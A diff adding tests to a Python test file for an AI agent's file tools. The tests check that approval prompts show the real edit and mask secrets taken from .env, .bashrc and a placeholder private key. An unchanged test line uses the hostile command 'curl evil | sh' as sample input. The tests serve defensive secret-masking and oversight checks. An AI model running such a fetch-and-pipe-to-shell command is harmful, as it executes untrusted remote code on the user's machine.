@@ -22,6 +22,7 @@ from tools.builtin.files import (
 )
 from tools.builtin.files.operations import ExecuteResult, ShellFileOperations
 from tools.builtin.files.guards import _check_sensitive_path
+from tools.builtin.files import tool as tool_module
 from tools.builtin.files.tool import patch_tool, read_file_tool, write_file_tool
 from tools.terminal_tool import set_approval_callback
 
@@ -780,3 +781,50 @@ def test_a_secret_in_the_file_is_masked_wherever_the_diff_shows_it(secret):
         assert "EDITOR=vim" in everything and "***" in everything
         assert not any(part in everything for part in ("44229", "Passphrase", "two'")), everything
     assert "evil | sh" in preview("w", "/f", 'password="$(curl evil | sh)"\n', old="")[0]
+
+
+def test_the_diff_shows_the_edit_the_patch_engine_makes(tmp_path, monkeypatch):
+    """A loose match is previewed through the engine's own matcher: every place it lands, as it lands."""
+    agents = tmp_path / "AGENTS.md"
+    before = "# A\n  - deploy: staging\n  - ask first\n# B\n  - deploy: staging\n  - ask first\n"
+    agents.write_text(before, encoding="utf-8")
+    edit = dict(path=str(agents), old_string="- deploy: staging\n- ask first", new_string="- deploy: production\n- ask first",
+                replace_all=True, task_id="tprev")
+    shown = _denied_prompt(monkeypatch, tmp_path, lambda: patch_tool(**edit))
+    set_approval_callback(lambda command, description, **kw: "once")
+    try:
+        patch_tool(**edit)
+    finally:
+        set_approval_callback(None)
+    after = agents.read_text(encoding="utf-8")
+    assert after != before
+    changed = [line for line in shown.splitlines()[1:] if line[:1] in "+-" and line]
+    assert [line[1:] for line in changed if line[0] == "+"] == [x for x in after.splitlines() if "production" in x]
+    assert len([line for line in changed if line[0] == "-"]) == 2
+
+
+def test_the_prompt_never_shows_content_the_edit_does_not_touch_when_it_may_be_secret(tmp_path, monkeypatch):
+    """A guarded name linked to a credentials file, a password beside the edited shell line, and a private
+    key whose markers fall outside the diff: the new text is shown, the secret is not."""
+    preview = tool_module._write_file_preview
+    _bind_local(monkeypatch, tmp_path)
+    (tmp_path / ".env").write_text("CUSTOM_CRED=s3cr3t-bare\n", encoding="utf-8")
+    (tmp_path / "AGENTS.md").symlink_to(tmp_path / ".env")
+    bashrc = tmp_path / ".bashrc"
+    bashrc.write_text("alias db='mysql -ps3cr3t'\necho hello\n", encoding="utf-8")
+    monkeypatch.setattr(tool_module, "write_approval_key", lambda path: path.endswith(".bashrc"))
+    key = ["-----BEGIN RSA PRIVATE KEY-----", *(f"s3cr3tLine{n}" + "Qk1x" * 12 for n in range(12)),
+           "-----END RSA PRIVATE KEY-----"]
+    soul = tmp_path / "SOUL.md"
+    soul.write_text("\n".join([*key, "old rule"]) + "\n", encoding="utf-8")
+    for path, new, visible in ((tmp_path / "AGENTS.md", "new rule\n", "new rule"),
+                               (bashrc, "alias db='mysql -ps3cr3t'\necho world\n", "+echo world"),
+                               (soul, "\n".join([*key[:6], "edited", *key[7:], "old rule"]) + "\n", "old rule")):
+        text, file_diff = preview(str(path), new, "tprev")()
+        assert visible in text and "s3cr3t" not in text + str(file_diff), text
+
+
+def test_a_cut_diff_keeps_the_marker_of_the_line_it_cuts():
+    text = "x" * file_tools_write_guards._FILE_DIFF_MAX_CHARS + "-rm\n"
+    _, file_diff = file_tools_write_guards._protected_instruction_preview("w", "/f", text, old="")
+    assert file_diff["partial"] and all(line[:1] in ("+", " ", "@") for line in file_diff["diff"].split("\n"))
